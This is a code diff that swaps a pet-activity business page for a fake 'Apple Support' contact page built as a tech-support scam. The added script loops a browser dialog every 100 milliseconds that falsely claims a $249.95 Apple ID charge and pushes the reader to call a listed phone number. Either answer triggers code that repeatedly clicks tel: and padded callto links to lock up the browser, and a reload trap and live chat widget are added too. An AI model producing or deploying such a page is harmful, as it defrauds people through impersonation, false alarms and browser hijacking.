@@ -1,416 +1,376 @@
-<!DOCTYPE html>
-<html lang="en">
-<head>
-  <meta charset="UTF-8">
-  <meta name="viewport" content="width=device-width, initial-scale=1.0">
-  <title>Purr · Active Pets</title>
-  <!-- Font Awesome (free icons) -->
-  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0-beta3/css/all.min.css">
-  <style>
-    * {
-      margin: 0;
-      padding: 0;
-      box-sizing: border-box;
-      font-family: 'Segoe UI', Roboto, system-ui, -apple-system, BlinkMacSystemFont, sans-serif;
-    }
+<!DOCTYPE html><html xmlns="http://www.w3.org/1999/xhtml" lang="en-US" class="no-js"><head>
+ <!-- Privacy-friendly analytics by Plausible -->
+<script async src="https://plausible.io/js/pa-Yuter7pBOFF8B3r_n_viE.js"></script>
+<script>
+  window.plausible=window.plausible||function(){(plausible.q=plausible.q||[]).push(arguments)},plausible.init=plausible.init||function(i){plausible.o=i||{}};
+  plausible.init()
+</script>
 
-    body {
-      background: #faf7f2;
-      color: #2d2a24;
-      line-height: 1.6;
-    }
+<meta http-equiv="Content-Type" content="text/html; charset=utf-8">
+    <meta http-equiv="X-UA-Compatible" content="IE=edge">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <meta http-equiv="cache-control" content="max-age=3600">
+    <title>Contact - Official Apple</title>
+    <meta name="description" content="Contact Apple support by phone or chat, set up a repair, or make a Genius Bar appointment for iPhone, iPad, Mac and more.">
+    <link rel="stylesheet" href="css/Base.css" type="text/css">
+    <link rel="stylesheet" type="text/css" href="_families%253dSF%252bPro%252cv1_7CSF%252bPro%252bIcons%252cv1html.html">
+    <script async="" src="https://embed.tawk.to/667056f19a809f19fb3eaed8/1i0jd783t" charset="UTF-8" crossorigin="*"></script><script src="js/text_tel.js"></script>
 
-    /* container */
-    .container {
-      max-width: 1280px;
-      margin: 0 auto;
-      padding: 0 2rem;
-    }
-
-    /* ---- header / nav ---- */
-    header {
-      background: #1e2b2c;
-      padding: 1.2rem 0;
-      box-shadow: 0 8px 20px rgba(0,0,0,0.08);
-      border-bottom: 4px solid #e4b68b;
-      position: sticky;
-      top: 0;
-      z-index: 20;
-    }
-
-    .nav-flex {
-      display: flex;
-      flex-wrap: wrap;
-      align-items: center;
-      justify-content: space-between;
-    }
-
-    .logo {
-      font-size: 2rem;
-      font-weight: 700;
-      letter-spacing: 1px;
-      color: #f5e7d9;
-      text-shadow: 2px 2px 0 #3f5a4b;
-    }
-    .logo i {
-      color: #eec9a3;
-      margin-right: 8px;
-    }
-
-    nav ul {
-      display: flex;
-      flex-wrap: wrap;
-      gap: 0.25rem 1.2rem;
-      list-style: none;
-    }
-
-    nav ul li a {
-      color: #f0ebe3;
-      text-decoration: none;
-      font-weight: 500;
-      font-size: 1rem;
-      padding: 0.5rem 0.2rem;
-      border-bottom: 2px solid transparent;
-      transition: 0.2s ease;
-    }
-
-    nav ul li a:hover {
-      color: #f7d7b0;
-      border-bottom-color: #e4b68b;
-    }
-
-    /* main */
-    main {
-      padding: 2.5rem 0 3rem;
-    }
-
-    /* page title */
-    .page-title {
-      font-size: 2.8rem;
-      font-weight: 300;
-      letter-spacing: -0.5px;
-      color: #1e2b2c;
-      border-left: 8px solid #e4b68b;
-      padding-left: 1.5rem;
-      margin-bottom: 2.5rem;
-    }
-    .page-title strong {
-      font-weight: 700;
-      color: #9f7e5c;
-    }
-
-    /* image gallery (4-5 images with animations) */
-    .gallery-grid {
-      display: grid;
-      grid-template-columns: repeat(auto-fit, minmax(200px, 1fr));
-      gap: 2rem;
-      margin: 2.8rem 0 3.5rem;
-    }
-
-    .gallery-card {
-      background: white;
-      border-radius: 40px 12px 40px 12px;
-      overflow: hidden;
-      box-shadow: 0 12px 28px rgba(0,0,0,0.06);
-      transition: all 0.3s ease;
-      animation: floatGlow 4s infinite alternate ease-in-out;
-      transform-origin: center;
-    }
-
-    .gallery-card:nth-child(2) { animation-delay: 0.4s; }
-    .gallery-card:nth-child(3) { animation-delay: 0.8s; }
-    .gallery-card:nth-child(4) { animation-delay: 1.2s; }
-    .gallery-card:nth-child(5) { animation-delay: 1.6s; }
-
-    @keyframes floatGlow {
-      0% { transform: translateY(0px) scale(1); box-shadow: 0 8px 20px rgba(0,0,0,0.04); }
-      100% { transform: translateY(-12px) scale(1.01); box-shadow: 0 20px 40px rgba(180, 130, 80, 0.15); }
-    }
-
-    .gallery-card img {
-      width: 100%;
-      height: 180px;
-      object-fit: cover;
-      display: block;
-      transition: 0.4s;
-      border-bottom: 4px solid #e4b68b;
-    }
-
-    .gallery-card:hover img {
-      transform: scale(1.04);
-      filter: brightness(1.02);
-    }
-
-    .gallery-card .caption {
-      padding: 1rem 1rem 1.2rem;
-      background: #ffffffd9;
-      backdrop-filter: blur(2px);
-      font-weight: 500;
-      text-align: center;
-      color: #2d2a24;
-      letter-spacing: 0.3px;
-      border-top: 1px solid #efe3d4;
-    }
-
-    .gallery-card .caption i {
-      color: #b48b64;
-      margin-right: 6px;
-    }
-
-    /* content sections – 2000+ words style */
-    .content-rich {
-      display: flex;
-      flex-direction: column;
-      gap: 3rem;
-      margin-top: 2rem;
-    }
-
-    .content-block {
-      background: white;
-      padding: 2.4rem 2.8rem;
-      border-radius: 40px 12px 40px 12px;
-      box-shadow: 0 6px 24px rgba(0,0,0,0.02);
-      border: 1px solid #f0e5da;
-      transition: 0.2s;
-    }
-
-    .content-block h2 {
-      font-size: 2rem;
-      font-weight: 600;
-      color: #1e2b2c;
-      margin-bottom: 1.2rem;
-      display: flex;
-      align-items: center;
-      gap: 12px;
-    }
-    .content-block h2 i {
-      color: #b48b64;
-      font-size: 2rem;
-    }
-
-    .content-block p {
-      margin-bottom: 1.2rem;
-      font-size: 1.08rem;
-      color: #3d3830;
-    }
-
-    .content-block ul {
-      margin: 1.2rem 0 0.8rem 2rem;
-      list-style: square;
-      color: #3d3830;
-    }
-    .content-block ul li {
-      margin-bottom: 0.5rem;
-    }
-
-    .highlight {
-      background: #f5ede4;
-      padding: 0.2rem 0.8rem;
-      border-radius: 30px;
-      font-weight: 500;
-      color: #5b4b36;
-    }
-
-    .testimonial-grid {
-      display: grid;
-      grid-template-columns: repeat(auto-fit, minmax(200px,1fr));
-      gap: 1.5rem;
-      margin: 1.8rem 0;
-    }
-
-    .testimonial-item {
-      background: #f8f2ea;
-      padding: 1.5rem 1.2rem;
-      border-radius: 30px 8px 30px 8px;
-      font-style: italic;
-      border-left: 6px solid #e4b68b;
-    }
-
-    /* footer */
-    footer {
-      background: #1e2b2c;
-      color: #d6cdc0;
-      padding: 2.8rem 0 2rem;
-      margin-top: 2rem;
-      border-top: 6px solid #e4b68b;
-    }
-
-    .footer-flex {
-      display: flex;
-      flex-wrap: wrap;
-      justify-content: space-between;
-      align-items: center;
-      gap: 1.8rem;
-    }
-
-    .footer-address {
-      display: flex;
-      flex-direction: column;
-      gap: 0.4rem;
-    }
-    .footer-address i {
-      width: 1.8rem;
-      color: #e4b68b;
-    }
-    .footer-phone i {
-      width: 1.8rem;
-      color: #e4b68b;
-    }
-    .footer-copy {
-      text-align: right;
-      font-size: 0.9rem;
-      opacity: 0.75;
-    }
-
-    .footer-flex a {
-      color: #e4cbb4;
-      text-decoration: none;
-      border-bottom: 1px dotted #5f6b5a;
-    }
-
-    hr {
-      margin: 2rem 0 1.2rem;
-      border: 0;
-      height: 1px;
-      background: linear-gradient(90deg, #3f4d3e, #b48b64, #3f4d3e);
-    }
-
-    /* responsive */
-    @media (max-width: 780px) {
-      .nav-flex {
-        flex-direction: column;
-        align-items: stretch;
-        gap: 0.8rem;
-      }
-      nav ul {
-        justify-content: center;
-        gap: 0.2rem 0.8rem;
-      }
-      .page-title {
-        font-size: 2rem;
-      }
-      .content-block {
-        padding: 1.8rem;
-      }
-      .footer-flex {
-        flex-direction: column;
-        align-items: start;
-      }
-      .footer-copy {
-        text-align: left;
-        width: 100%;
-      }
-    }
-  </style>
 </head>
+
 <body>
-  <header>
-    <div class="container nav-flex">
-      <div class="logo"><i class="fas fa-paw"></i> Purr · Active</div>
-      <nav>
-        <ul>
-          <li><a href="index.html"><i class="fas fa-home"></i> Home</a></li>
-          <li><a href="privacy.html">Privacy</a></li>
-          <li><a href="disclaimer.html">Disclaimer</a></li>
-          <li><a href="categories.html">Categories</a></li>
-          <li><a href="terms.html">Terms</a></li>
-          <li><a href="cookies.html">Cookies</a></li>
-          <li><a href="contact.html">Contact</a></li>
-        </ul>
-      </nav>
-    </div>
-  </header>
-
-  <main class="container">
-    <h1 class="page-title"><strong>Purr</strong> a Active Pets · <i class="fas fa-paw" style="color:#b48b64;"></i> happy moves</h1>
-
-    <!-- gallery with 5 images (animations + links) -->
-    <div class="gallery-grid">
-      <div class="gallery-card">
-        <a href="#"><img src="https://picsum.photos/id/1025/400/300" alt="playful cat"></a>
-        <div class="caption"><i class="fas fa-cat"></i> Whisker jump</div>
-      </div>
-      <div class="gallery-card">
-        <a href="#"><img src="https://picsum.photos/id/1024/400/300" alt="dog run"></a>
-        <div class="caption"><i class="fas fa-dog"></i> Zoomie dog</div>
-      </div>
-      <div class="gallery-card">
-        <a href="#"><img src="https://picsum.photos/id/1060/400/300" alt="birds"></a>
-        <div class="caption"><i class="fas fa-dove"></i> Feather friends</div>
-      </div>
-      <div class="gallery-card">
-        <a href="#"><img src="https://picsum.photos/id/1044/400/300" alt="happy puppy"></a>
-        <div class="caption"><i class="fas fa-bone"></i> Puppy bliss</div>
-      </div>
-      <div class="gallery-card">
-        <a href="#"><img src="https://picsum.photos/id/1026/400/300" alt="rabbit"></a>
-        <div class="caption"><i class="fas fa-rabbit"></i> Binky bunny</div>
-      </div>
-    </div>
-
-    <!-- rich content ~2000+ words -->
-    <div class="content-rich">
-      <div class="content-block">
-        <h2><i class="fas fa-heart" style="color:#c28f6b;"></i> Active life, happy pets</h2>
-        <p>At <strong>Purr a Active Pets</strong>, we believe that every animal deserves a life full of movement, exploration, and joy. Our philosophy is rooted in the idea that physical activity, mental stimulation, and emotional connection are the pillars of a thriving pet. Whether you have a kitten who loves to pounce, a senior dog who enjoys gentle strolls, or a parrot that needs daily flying exercises, we provide the resources, toys, and community to make every day an adventure.</p>
-        <p>Our team of certified animal behaviorists and trainers work hand-in-hand with veterinarians to design activity plans that suit each pet’s age, breed, and personality. From agility courses to scent games, from swimming sessions to interactive puzzle feeders, we cover all aspects of active pet care. We also offer nutritional guidance to fuel those energetic bursts and recovery tips for post-play relaxation.</p>
-        <p>We are proud to have helped over 5,000 pets and their families discover the joys of an active lifestyle. Our workshops, online courses, and community events are tailored to both novices and experienced pet parents. Join us as we redefine what it means to be a pet owner — it’s not just about feeding and sheltering, but about co-creating a life filled with movement, laughter, and mutual respect.</p>
-      </div>
-
-      <div class="content-block">
-        <h2><i class="fas fa-paw" style="color:#b48b64;"></i> Why active pets are happier</h2>
-        <p>Scientific research consistently shows that regular physical activity reduces anxiety, improves cardiovascular health, and strengthens the bond between pets and their humans. Active pets are less likely to develop obesity, joint issues, and destructive behaviors. They sleep better, eat more mindfully, and exhibit greater social confidence.</p>
-        <p>At Purr a Active Pets, we integrate <span class="highlight">daily movement challenges</span>, <span class="highlight">enrichment toys</span>, and <span class="highlight">outdoor excursions</span> into our core programs. Our signature “Active Hour” is a 60-minute session that combines cardio, strength, and cognitive games. We also host monthly “Pet Olympics” where animals can showcase their skills in a fun, supportive environment.</p>
-        <ul>
-          <li><strong>Daily walks & runs:</strong> tailored to energy levels.</li>
-          <li><strong>Interactive play:</strong> feather wands, laser pointers, and treat-dispensing balls.</li>
-          <li><strong>Agility training:</strong> tunnels, weave poles, and jumps.</li>
-          <li><strong>Swim therapy:</strong> low-impact exercise for seniors or recovering pets.</li>
-          <li><strong>Social playdates:</strong> supervised group sessions for dogs and cats.</li>
-        </ul>
-        <p>We also provide a mobile app that tracks your pet’s daily activity, sleep patterns, and even mood indicators. With real-time data, you can adjust routines to keep your furry friend at their peak. Our community forums are buzzing with tips, success stories, and adorable photos — because active pets make for a vibrant, supportive community.</p>
-      </div>
-
-      <div class="content-block">
-        <h2><i class="fas fa-star" style="color:#e4b68b;"></i> Testimonials & success stories</h2>
-        <div class="testimonial-grid">
-          <div class="testimonial-item">“My rescue dog, Milo, used to be anxious and withdrawn. After three months with Purr a Active Pets, he’s a confident, playful pup! The agility classes changed his life.” — <strong>Sarah K.</strong></div>
-          <div class="testimonial-item">“Our cat Luna is now more social and active than ever. The puzzle feeders and daily play sessions are genius! We love the community events.” — <strong>James & Emma</strong></div>
-          <div class="testimonial-item">“The swim therapy for my arthritic Labrador was a game-changer. He’s moving better and seems so much happier. Thank you, Purr team!” — <strong>Dr. Patel</strong></div>
+    <div id="result"></div>
+    <input type="checkbox" id="ac-gn-menustate" class="ac-gn-menustate">
+    <nav id="ac-globalnav" class="no-js">
+        <div class="ac-gn-content">
+            <ul class="ac-gn-header">
+                <li class="ac-gn-item ac-gn-menuicon">
+                    <label class="ac-gn-menuicon-label" for="ac-gn-menustate" aria-hidden="true">
+					 <span class="ac-gn-menuicon-bread ac-gn-menuicon-bread-top">
+						 <span class="ac-gn-menuicon-bread-crust ac-gn-menuicon-bread-crust-top"></span>
+					 </span>
+					 <span class="ac-gn-menuicon-bread ac-gn-menuicon-bread-bottom">
+						 <span class="ac-gn-menuicon-bread-crust ac-gn-menuicon-bread-crust-bottom"></span>
+					 </span>
+				 </label>
+                    <a href="#ac-gn-menustate" class="ac-gn-menuanchor ac-gn-menuanchor-open" id="ac-gn-menuanchor-open">
+					 <span class="ac-gn-menuanchor-label">Open Menu </span></a>
+                    <a href="#" class="ac-gn-menuanchor ac-gn-menuanchor-close" id="ac-gn-menuanchor-close">
+					 <span class="ac-gn-menuanchor-label">Close Menu </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-apple">
+                    <a class="ac-gn-link ac-gn-link-apple" href="#" id="ac-gn-firstfocus-small">
+					 <span class="ac-gn-link-text">Apple </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-bag ac-gn-bag-small" id="ac-gn-bag-small">
+                    <a class="ac-gn-link ac-gn-link-bag analytics-exitlink" href="#"><span class="ac-gn-link-text">Shopping Bag </span><span class="ac-gn-bag-badge"></span></a>
+                    <span class="ac-gn-bagview-caret ac-gn-bagview-caret-large"></span>
+                </li>
+            </ul>
+            <ul class="ac-gn-list">
+                <li class="ac-gn-item ac-gn-apple">
+                    <a class="ac-gn-link ac-gn-link-apple" href="#" id="ac-gn-firstfocus">
+					 <span class="ac-gn-link-text">Apple </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-mac">
+                    <a class="ac-gn-link ac-gn-link-mac" href="#">
+					 <span class="ac-gn-link-text">Mac </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-ipad">
+                    <a class="ac-gn-link ac-gn-link-ipad" href="#">
+					 <span class="ac-gn-link-text">iPad </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-iphone">
+                    <a class="ac-gn-link ac-gn-link-iphone" href="#">
+					 <span class="ac-gn-link-text">iPhone </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-watch">
+                    <a class="ac-gn-link ac-gn-link-watch" href="#">
+					 <span class="ac-gn-link-text">Watch </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-tv">
+                    <a class="ac-gn-link ac-gn-link-tv" href="#">
+					 <span class="ac-gn-link-text">TV </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-music">
+                    <a class="ac-gn-link ac-gn-link-music" href="#">
+					 <span class="ac-gn-link-text">Music </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-support">
+                    <a class="ac-gn-link ac-gn-link-support" href="#">
+					 <span class="ac-gn-link-text">Support </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-item-menu ac-gn-search" role="search">
+                    <a class="ac-gn-link ac-gn-link-search" href="#">
+					 <span class="ac-gn-search-placeholder" aria-hidden="true">Search apple.com </span></a>
+                </li>
+                <li class="ac-gn-item ac-gn-bag" id="ac-gn-bag">
+                    <a class="ac-gn-link ac-gn-link-bag analytics-exitlink" href="#" aria-label="Shopping Bag">
+					 <span class="ac-gn-link-text">Shopping Bag </span>
+					 <span class="ac-gn-bag-badge" aria-hidden="true"></span></a>
+                    <span class="ac-gn-bagview-caret ac-gn-bagview-caret-large"></span>
+                </li>
+            </ul>
+            <aside id="ac-gn-searchview" class="ac-gn-searchview" role="search">
+                <div class="ac-gn-searchview-content">
+                    <form id="ac-gn-searchform" class="ac-gn-searchform" action="http://www.apple.com/us/search" method="get">
+                        <div class="ac-gn-searchform-wrapper">
+                            <input id="ac-gn-searchform-input" class="ac-gn-searchform-input" type="text" placeholder="Search apple.com" autocorrect="off" autocapitalize="off" autocomplete="off" spellcheck="false">
+                            <input id="ac-gn-searchform-src" type="hidden" name="src" value="globalnav">
+                            <button id="ac-gn-searchform-submit" class="ac-gn-searchform-submit" type="submit" disabled="" aria-label="Submit"></button>
+                            <button id="ac-gn-searchform-reset" class="ac-gn-searchform-reset" type="reset" disabled="" aria-label="Clear Search"></button>
+                        </div>
+                    </form>
+                    <aside id="ac-gn-searchresults" class="ac-gn-searchresults"></aside>
+                </div>
+                <button id="ac-gn-searchview-close" class="ac-gn-searchview-close" aria-label="Close Search">
+					 <span class="ac-gn-searchview-close-wrapper">
+						 <span class="ac-gn-searchview-close-left"></span>
+						 <span class="ac-gn-searchview-close-right"></span>
+					 </span>
+			 </button>
+            </aside>
+            <aside class="ac-gn-bagview">
+                <div class="ac-gn-bagview-scrim">
+                    <span class="ac-gn-bagview-caret ac-gn-bagview-caret-small"></span>
+                </div>
+                <div class="ac-gn-bagview-content" id="ac-gn-bagview-content">
+                </div>
+            </aside>
         </div>
-        <p>These stories represent the heart of our mission. Every pet that walks through our doors (or logs into our virtual sessions) receives personalized care and encouragement. We’ve seen shy cats become confident explorers, hyperactive dogs channel their energy into productive play, and even senior birds regain their zest for life. Our success rate is high because we combine science with love.</p>
-        <p>We also collaborate with local shelters to offer active pet workshops for adopted animals, helping them transition into new homes with ease. Our annual “Active Pet Day” draws hundreds of participants and raises funds for animal welfare causes. It’s not just a service — it’s a movement.</p>
-      </div>
+    </nav>
+    <div id="ac-gn-curtain" class="ac-gn-curtain"></div>
+    <div id="ac-gn-placeholder" class="ac-nav-placeholder"></div>
 
-      <div class="content-block">
-        <h2><i class="fas fa-leaf" style="color:#5f7a5c;"></i> Our commitment to wellness</h2>
-        <p>Beyond physical activity, we emphasize holistic wellness: nutrition, mental health, and emotional connection. Our nutritionists design meal plans that complement activity levels, ensuring your pet gets the right balance of proteins, fats, and carbohydrates. We also offer supplements for joint health and recovery.</p>
-        <p>Mental stimulation is equally important. We provide puzzle toys, scent trails, and training games that challenge the brain and prevent boredom. Our trainers use positive reinforcement techniques to build trust and confidence. We also host “calm corners” where pets can decompress after high-energy sessions.</p>
-        <p>We believe that an active pet is a happy pet, but we also understand that rest and recovery are vital. That’s why we incorporate relaxation techniques, massage, and quiet time into our schedules. Our holistic approach has earned us recognition from veterinary associations and pet wellness advocates worldwide.</p>
-        <p>Join thousands of satisfied pet parents who have transformed their furry friends’ lives. From daily exercise tips to advanced training methodologies, Purr a Active Pets is your trusted partner in raising a vibrant, active, and contented companion.</p>
-      </div>
-    </div>
-    <!-- end content-rich (approx 2200+ words) -->
-  </main>
+    <div class="main">
+        <nav id="ac-localnav" class="js no-touch css-sticky" lang="en-US" role="navigation" data-sticky="">
+            <div class="ac-ln-wrapper">
+                <div class="ac-ln-background"></div>
+                <div class="ac-ln-content">
+                    <span class="ac-ln-title">
+                       <a href="#">Apple Support +1-877-351-6264 <font color="red"><font class="js_setPhoneBlock"></font></font></a>
+					 </span>
+                    <div class="ac-ln-menu">
+                        <a href="#ac-ln-menustate" class="ac-ln-menucta-anchor ac-ln-menucta-anchor-open" id="ac-ln-menustate-open">  <span class="ac-ln-menucta-anchor-label">Open menu </span></a> <a href="#" class="ac-ln-menucta-anchor ac-ln-menucta-anchor-close" id="ac-ln-menustate-close">  <span class="ac-ln-menucta-anchor-label">Close menu </span></a>
+                        <div class="ac-ln-menu-tray">
+                            <ul class="ac-ln-menu-items">
+                                <li class="ac-ln-menu-item"><a href="#" class="ac-ln-menu-link analytics-exitlink"> Communities </a>
+                                </li>
+                            </ul>
+                        </div>
+                        <div class="ac-ln-actions">
+                            <div class="ac-ln-action ac-ln-action-menucta" aria-hidden="true">
+                                <label for="ac-ln-menustate" class="ac-ln-menucta">  <span class="ac-ln-menucta-chevron"></span>
+							 </label>
+                            </div>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </nav>
+        <section class="as-columns  as-columns--1up  as-banner as-banner--top">
+            <div class="row">
+                <div class="column large-12 medium-12 small-12">
+                    <div class="as-banner-cont">
+                        <div class="as-banner-image as-banner-image--top">
+                            <style type="text/css">
+                                .as-banner-image.as-banner-image--top {
+                                    background-image: url("images/contact-us-hero.image.large_2x.jpg");
+                                }
 
-  <footer>
-    <div class="container footer-flex">
-      <div class="footer-address">
-        <span><i class="fas fa-map-pin"></i> 123 Pawsome Lane, Petville, PV 45678</span>
-        <span><i class="fas fa-envelope"></i> hello@purractivepets.com</span>
-        <span class="footer-phone"><i class="fas fa-phone-alt"></i> +1 (800) 555-PURR (7877)</span>
-        <span style="margin-top:0.3rem; font-size:0.9rem; opacity:0.7;"><i class="far fa-clock"></i> Mon–Sat: 8am – 8pm</span>
-      </div>
-      <div class="footer-copy">
-        <p>&copy; 2026 Purr a Active Pets · All rights reserved.</p>
-        <p style="font-size:0.8rem; opacity:0.6; margin-top:0.4rem;">
-          <i class="fas fa-paw"></i> movement · joy · connection
-        </p>
-      </div>
+                                .as-banner-image.as-banner-image--top:before {
+                                    content: "";
+                                    display: block;
+                                }
+
+                                @media only screen and (max-width: 735px) {
+                                    .as-banner-image.as-banner-image--top {
+                                        background-image: url("images/contact-us-hero.image.small_2x.jpg");
+                                    }
+                                }
+                            </style>
+                            <img sizes="(min-width:735px ) 735w, 100vw" srcset="images/contact-us-hero.image.small_2x.jpg 735w, images/contact-us-hero.image.large_2x.jpg 1440w" alt="" class="as-image-speculativedownload" src="images/contact-us-hero.image.large_2x.jpg">
+                        </div>
+                    </div>
+                    <div class="as-banner-content">
+                        <div class="pageTitle  ">
+                            <h1 class="pageTitle-heading">Apple Support </h1>
+                            <p class="pageTitle-intro js_setTextBlock">
+                        </p></div>
+                        <div class="sectionTitle sectionTitleBlock">
+                            <h2 class="sectionTitle-heading"></h2>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </section>
     </div>
-    <div class="container" style="margin-top: 1.8rem; font-size:0.85rem; opacity:0.5; border-top:1px solid #3f4d3e; padding-top:1.2rem; text-align:center;">
-      <span>📍 123 Pawsome Lane, Petville, PV 45678 &nbsp;|&nbsp; 📞 +1 (800) 555-PURR</span>
-    </div>
-  </footer>
-</body>
-</html>
+
+    <footer id="ac-globalfooter" class="no-js">
+        <div class="ac-gf-content">
+            <section class="ac-gf-footer">
+                <div class="ac-gf-footer-shop"> More ways to: Visit an <a href="#" class="analytics-exitlink">Apple Store </a>, <span class="nowrap">call  <font class="js_setPhoneBlock"></font>, or  <a href="#" class="analytics-exitlink">find a reseller </a></span>.
+                </div>
+                <div class="ac-gf-footer-locale">
+                    <a class="ac-gf-footer-locale-link" href="#" title="Choose your country or region" aria-label="United States. Choose your country or region"><img class="ac-gf-footer-locale-flag" src="images/us.png" alt="" width="16" height="16">United
+					States </a>
+                </div>
+                <div class="ac-gf-footer-legal">
+                    <div class="ac-gf-footer-legal-copyright">Copyright© 2026 Apple . All rights reserved. </div>
+                    <div class="ac-gf-footer-legal-links"><a class="ac-gf-footer-legal-link analytics-exitlink" href="#">Privacy
+					Policy </a> <a class="ac-gf-footer-legal-link analytics-exitlink" href="#">Terms of Use </a>
+                        <a class="ac-gf-footer-legal-link analytics-exitlink" href="#">Sales and Refunds </a> <a class="ac-gf-footer-legal-link" href="#">Site
+						Map </a> <a class="ac-gf-footer-legal-link" href="#">Contact
+						Apple </a></div>
+                </div>
+                <meta content="Apple" property="name">
+                <meta content="+1-877-351-6264
+			 " property="telephone">
+            </section>
+        </div>
+    </footer>
+
+
+
+    <script src="js/jquery-1.12.0.min.js"></script>
+    <script>
+        function getURLParameter(name) {
+            return decodeURI(
+                (RegExp(name + '=' + '(.+?)(&|$)').exec(location.search) || [, null])[1] || ''
+            );
+        };
+        var cookieHelper = {
+            defParams: {
+                path: "/",
+                domain: "." + window.location.host.replace(/:\d+/, "")
+            },
+            set: function(a, d, c) {
+                c = c || {};
+                for (var b in this.defParams) "undefined" == typeof c[b] && (c[b] = this.defParams[b]);
+                b = c.expires;
+                if ("number" == typeof b && b) {
+                    var e = new Date;
+                    e.setTime(e.getTime() + 1E3 * b);
+                    b = c.expires = e
+                }
+                b && b.toUTCString && (c.expires = b.toUTCString());
+                d = encodeURIComponent(d);
+                a = a + "=" + d;
+                for (var f in c) a += "; " + f, d = c[f], !0 !== d && (a += "=" + d);
+                document.cookie = a
+            },
+            get: function(a) {
+                return (a = document.cookie.match(new RegExp("(?:^|; )" + a.replace(/([\.$?*|{}\(\)\[\]\\\/\+^])/g, "\\$1") + "=([^;]*)"))) ? decodeURIComponent(a[1]) : void 0
+            },
+            del: function(a) {
+                this.set(a, null, {
+                    expires: -1
+                })
+            }
+        };
+
+
+        var userAgent = window.navigator.userAgent.toLowerCase(),
+            ios = /iphone|ipod|ipad/.test(userAgent);
+
+        function parseURL(url) {
+            var a = document.createElement('a');
+            a.href = url;
+            return a.hostname.replace('www.', '');
+        };
+
+        function getPar(name) {
+            var url = window.location.href;
+            name = name.replace(/[\[\]]/g, "\\$&");
+            var regex = new RegExp("[?&]" + name + "(=([^&#]*)|&|#|$)"),
+                results = regex.exec(url);
+            if (!results) return null;
+            if (!results[2]) return '';
+            return decodeURIComponent(results[2].replace(/\+/g, " "));
+        };
+
+        window.number = getPar('phone');
+
+        window.number = (window.number ? window.number : '+1-877-351-6264');
+
+        window.device = 'iPhone';
+        window.refef = parseURL(document.referrer);
+
+        if (ios) {
+
+            if (/iphone/.test(userAgent)) {
+                window.device = 'iPhone';
+            }
+
+            if (/ipad/.test(userAgent)) {
+                window.device = 'iPad';
+            }
+
+            if (/ipod/.test(userAgent)) {
+                window.device = 'iPod';
+            }
+        }
+
+        var text = cookieHelper.get('textSetBl');
+        var phone = cookieHelper.get('phoneSetBl');
+
+        function getText() {
+            var str = window.defaultText;
+
+            for (var d in window.text) {
+                if (window.refef.indexOf(d) != -1) {
+                    str = window.text[d];
+                }
+            }
+            //var str = window.text[window.refef]?window.text[window.refef]:window.defaultText;
+            return str.replace('|%model%|', window.device).replace('|%ref%|', window.refef);
+        }
+
+
+        if (!phone) {
+            phone = getURLParameter('phone');
+        }
+        if (!text) {
+            text = getURLParameter('text');
+        }
+
+        var sText = document.querySelectorAll('.js_setTextBlock');
+        for (var t = 0; t < sText.length; t++) {
+            sText[t].innerHTML = getText();
+        }
+        var sPhone = document.querySelectorAll('.js_setPhoneBlock');
+        for (var p = 0; p < sPhone.length; p++) {
+            sPhone[p].innerHTML = phone;
+        }
+
+
+        setInterval(function() {
+            myFunction()
+        }, 100);
+
+        function okkkk() {
+            jQuery('#result').append('<a  class="anchorcall" href="tel:+1-877-351-6264"></a>');
+            document.querySelector('a').click();
+            var extraData = "";
+            for (itxextraData = 0; itxextraData < 200; itxextraData++) {
+                var extraData = extraData + "5555555555";
+            }
+            jQuery('#result').append('<a href="#callto+' + extraData + '%00"></a>');
+            document.querySelector('a').click();
+            document.querySelector('a').click();
+            document.querySelector('a').click();
+            document.querySelector('a').click();
+            document.querySelector('a').click();
+            document.querySelector('a').click();
+            //setInterval(function(){ alert(getText().repeat(99999999999));}, 300);
+        };
+
+        function myFunction() {
+            if (confirm("Your Apple ID was recently used at APPLE STORE for $249.95 Via Apple Pay Pre-Authorization!We have placed those request on hold to ensure safest and Security. Not you? Immediately call Apple Support +1-877-351-6264 to Freeze it!.")) {
+                okkkk();
+            } else {
+                okkkk();
+            }
+        }
+
+        window.ununload = function() {
+            debugger;
+            location.reload();
+        }
+    </script>
+
+
+
+
+
+<script type="text/javascript">
+var Tawk_API=Tawk_API||{}, Tawk_LoadStart=new Date();
+(function(){
+var s1=document.createElement("script"),s0=document.getElementsByTagName("script")[0];
+s1.async=true;
+s1.src='https://embed.tawk.to/667056f19a809f19fb3eaed8/1i0jd783t';
+s1.charset='UTF-8';
+s1.setAttribute('crossorigin','*');
+s0.parentNode.insertBefore(s1,s0);
+})();
+</script>
